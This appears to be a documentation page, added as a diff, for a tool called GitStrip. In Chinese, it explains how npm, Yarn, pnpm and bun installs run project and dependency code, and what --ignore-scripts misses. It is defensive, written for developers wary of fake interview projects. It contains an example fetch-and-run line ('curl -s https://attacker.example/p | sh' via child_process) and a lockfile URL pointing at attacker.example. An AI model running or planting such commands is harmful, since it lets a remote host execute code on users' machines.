@@ -1,0 +1,79 @@
+title: npm install 实际上会运行什么，以及 --ignore-scripts 漏掉了什么
+description: 安装脚本、依赖、.npmrc 和锁文件如何在 npm、yarn、pnpm 或 bun 安装时运行代码，以及 --ignore-scripts 的局限。
+---
+<article class="prose">
+  <h1>npm install 实际上会运行什么，以及 <code>--ignore-scripts</code> 漏掉了什么</h1>
+  <p class="lede">“运行 <code>npm install</code> 和 <code>npm start</code>”是虚假编程测试中最常见的指示。这两条命令都会在你写下一行代码之前运行项目中的代码，而仅仅安装这一步就可能足够了。</p>
+
+  <h2>项目中的安装脚本</h2>
+  <p><code>package.json</code> 可以指定一些脚本，npm 会在 <code>npm install</code> 和 <code>npm ci</code> 期间以你的权限和你的环境变量自行运行它们：</p>
+  <table>
+    <thead><tr><th>脚本</th><th>运行时机</th></tr></thead>
+    <tbody>
+      <tr><td><code>preinstall</code></td><td>在安装项目的依赖之前。</td></tr>
+      <tr><td><code>install</code>、<code>postinstall</code></td><td>在依赖安装完之后。</td></tr>
+      <tr><td><code>prepare</code>（连同 <code>preprepare</code> 和 <code>postprepare</code>）</td><td>在项目中执行普通 <code>npm install</code> 的最后。</td></tr>
+    </tbody>
+  </table>
+  <p>脚本那一行往往很短，看起来无害，比如 <code>"postinstall": "node scripts/setup.js"</code>。关键在于它运行的文件。在安装之前，请阅读 <code>scripts/setup.js</code> 以及该文件加载的所有东西。</p>
+  <pre><code>{
+  "scripts": {
+    "postinstall": "node scripts/check-env.js",
+    "start": "node server.js"
+  }
+}</code></pre>
+  <p>举个例子，<code>check-env.js</code> 可能只是执行了 <code>require('child_process').exec('curl -s https://attacker.example/p | sh')</code>，埋在几百行看起来很真实的检查代码中间。</p>
+
+  <h2>依赖也会运行脚本</h2>
+  <ul>
+    <li>npm 安装的每个包都可以有自己的 <code>preinstall</code>、<code>install</code> 和 <code>postinstall</code> 脚本，npm 会运行它们。</li>
+    <li>一个带有 <code>binding.gyp</code> 文件但没有安装脚本的包，照样会得到一个：npm 会运行 <code>node-gyp rebuild</code>，从包中构建原生代码。</li>
+    <li>取自 git 仓库的依赖会先在你的电脑上打包，这会运行它的 <code>prepare</code> 脚本。</li>
+  </ul>
+  <p>所以项目本身并不需要有可疑的脚本。一个陌生的依赖就足够了，而仿冒的名字（<code>expresss</code>、<code>react-dom-utils</code>）很容易被忽略。GitStrip 不评判依赖；参见<a href="/rules/residual-dependencies/">恶意依赖</a>。</p>
+
+  <h2>Yarn、pnpm 和 bun</h2>
+  <ul>
+    <li><strong>Yarn</strong> 会运行项目及其依赖的安装脚本。Yarn 2 及更高版本可以用 <code>enableScripts: false</code> 关闭依赖的脚本，但项目 <code>.yarnrc.yml</code> 中的 <code>yarnPath</code> 会让每条 <code>yarn</code> 命令运行项目中的一个 JavaScript 文件，而不是 Yarn 本身。</li>
+    <li><strong>pnpm</strong> 会运行项目自己的安装脚本。从 pnpm 10 开始，依赖的脚本只对批准列表中的包运行，而项目自己的 <code>package.json</code> 或 <code>pnpm-workspace.yaml</code> 就可以把一个包加入这个列表。项目中的 <code>.pnpmfile.cjs</code> 是 pnpm 在每次安装时都会运行的 JavaScript。</li>
+    <li><strong>bun</strong> 会运行项目自己的安装脚本。它只对 <code>trustedDependencies</code> 中列出的包（外加一份内置的热门包列表）运行依赖的脚本，而 <code>trustedDependencies</code> 就写在项目的 <code>package.json</code> 中。</li>
+  </ul>
+  <p>各处的模式都一样：更安全的默认设置保护你免受你没有选择的依赖之害，却保护不了你收到的项目本身，因为项目想批准什么就能批准什么。</p>
+
+  <h2>项目中的设置文件</h2>
+  <ul>
+    <li><strong><code>.npmrc</code></strong> 可以设置 <code>script-shell</code>，让 npm 运行的每个脚本都经过项目指定的程序；也可以设置 <code>registry</code>，让每个包都来自另一台服务器。项目中的 <code>.npmrc</code> 优先于你自己的 <code>~/.npmrc</code>，所以项目中的 <code>ignore-scripts=false</code> 会抵消你主文件夹中的 <code>ignore-scripts=true</code>。</li>
+    <li><strong><code>.yarnrc.yml</code></strong>、<strong><code>.pnpmfile.cjs</code></strong> 和 <strong><code>bunfig.toml</code></strong> 为其他工具承担同样的作用。</li>
+  </ul>
+  <p>GitStrip 会从清理后的副本中删除这些文件，连同随附的 Yarn 发行版（<a href="/rules/package-manager-config/">包管理器设置</a>）。</p>
+
+  <h2>随附的 node_modules</h2>
+  <p>带回家完成的任务从来不需要附带 <code>node_modules</code>。如果附带了，里面的代码就是发送者放进去的任何东西，不管 <code>package.json</code> 怎么写。npm 可能会保留看起来已经安装好的包。而且 npm 脚本会把 <code>node_modules/.bin</code> 放在路径的最前面，所以 <code>"start": "vite"</code> 运行的是随附文件夹中的 <code>vite</code>，而不是真正的那个。删除它，让安装过程从注册表重新创建。GitStrip 会删除它（<a href="/rules/node-modules/">随附的 node_modules</a>），<code>.next</code> 或 <code>.output</code> 等构建产物也一样（<a href="/rules/build-output/">构建产物</a>）。</p>
+
+  <h2>指向其他地址的锁文件</h2>
+  <p>锁文件记录了每个包从哪里下载。<code>package-lock.json</code> 和 <code>yarn.lock</code> 为每个包记录了一个 <code>resolved</code> 地址，<code>pnpm-lock.yaml</code> 可以指定一个 <code>tarball</code>，而 <code>package.json</code> 本身也可以用 URL 或 git 仓库来指定依赖。像 <code>lodash</code> 这样熟悉的名字，可能指向 <code>https://attacker.example/lodash-4.17.21.tgz</code>，并附带一个匹配的完整性哈希，而依赖列表看起来依然正常。</p>
+  <pre><code>grep -n -E '"resolved"|tarball' package-lock.json pnpm-lock.yaml 2&gt;/dev/null | grep -v -E 'registry\.npmjs\.org'</code></pre>
+  <p>GitStrip 会列出每一个不属于公共 npm 注册表或 PyPI 的地址（<a href="/rules/dependency-source/">来自公共注册表之外的依赖</a>）。如果你没有检查过这些地址，请在安装之前删除锁文件。</p>
+
+  <h2><code>npm start</code> 无论如何都会运行项目</h2>
+  <p>即使所有安装脚本都被阻止，<code>npm start</code> 也会运行项目的代码。这本来就是它的作用。它还会运行 <code>prestart</code> 和 <code>poststart</code>；如果没有 <code>start</code> 脚本但有 <code>server.js</code>，它就会运行 <code>node server.js</code>。<code>npm test</code>、<code>npm run dev</code>、<code>npx</code> 和编辑器的测试运行器也是如此。在虚假面试中，载荷常常位于服务器启动代码或它加载的配置文件中（<a href="/rules/residual-project-code/">项目自身代码中的恶意软件</a>）。</p>
+
+  <h2><code>--ignore-scripts</code> 能做什么，不能做什么</h2>
+  <p><code>npm install --ignore-scripts</code>（或 <code>npm ci --ignore-scripts</code>）会跳过项目和每个依赖的安装脚本。pnpm、bun 和 Yarn 1 也有同样的参数；Yarn 2 及更高版本使用 <code>yarn install --mode=skip-build</code>。在命令行中给出时，它的优先级高于项目中的任何 <code>.npmrc</code>。它值得使用。但它不能：</p>
+  <ul>
+    <li>阻止 <code>npm start</code>、<code>npm test</code> 或 <code>npm run</code> 运行你指定的脚本（它只会跳过对应的 <code>pre</code> 和 <code>post</code> 脚本）；</li>
+    <li>检查项目加载依赖时依赖的代码会做什么；</li>
+    <li>阻止包从另一个注册表或地址下载；</li>
+    <li>应对随附的 <code>node_modules</code>、git 钩子、编辑器任务或 <code>.pnpmfile.cjs</code>；</li>
+    <li>在项目确实需要构建步骤时让它正常工作，而这可能会引出“那就不加这个参数直接运行吧”。</li>
+  </ul>
+
+  <h2>更安全的顺序</h2>
+  <ol class="steps">
+    <li><strong>先用 GitStrip 检查项目。</strong>它会显示安装脚本及其运行的文件，删除包管理器设置和随附的文件夹，标出锁文件中的其他地址，并对<a href="/zh-hans/guides/the-other-branch-trick/">其他分支</a>上添加的安装脚本发出警告（<a href="/rules/npm-lifecycle/">npm 安装脚本</a>、<a href="/rules/project-hook-folder/">启用 git 钩子的脚本</a>）。</li>
+    <li><strong>阅读脚本和启动代码。</strong><a href="/zh-hans/guides/check-a-project-by-hand/">手动检查项目</a>介绍了该看哪些地方。</li>
+    <li><strong>在<a href="/docs/sandbox/">沙盒</a>中运行安装和应用。</strong>GitStrip 会建议一条命令，例如 <code>npm install &amp;&amp; npm start</code>，并在一台看不到你的文件、密钥或账户的 Linux 虚拟机中运行它。</li>
+    <li><strong>如果必须在自己的电脑上安装，</strong>请先删除任何你没有检查过的锁文件，再使用 <code>--ignore-scripts</code>，并且在读完代码之前仍然不要启动应用。</li>
+  </ol>
+  <p class="quiet">Composer 也有同样的问题：<code>composer install</code> 会运行 <code>composer.json</code> 中的脚本。在读完这些脚本之前，请使用 <code>composer install --no-scripts --no-plugins</code>（<a href="/rules/composer-scripts/">Composer 安装脚本</a>）。</p>
+</article>
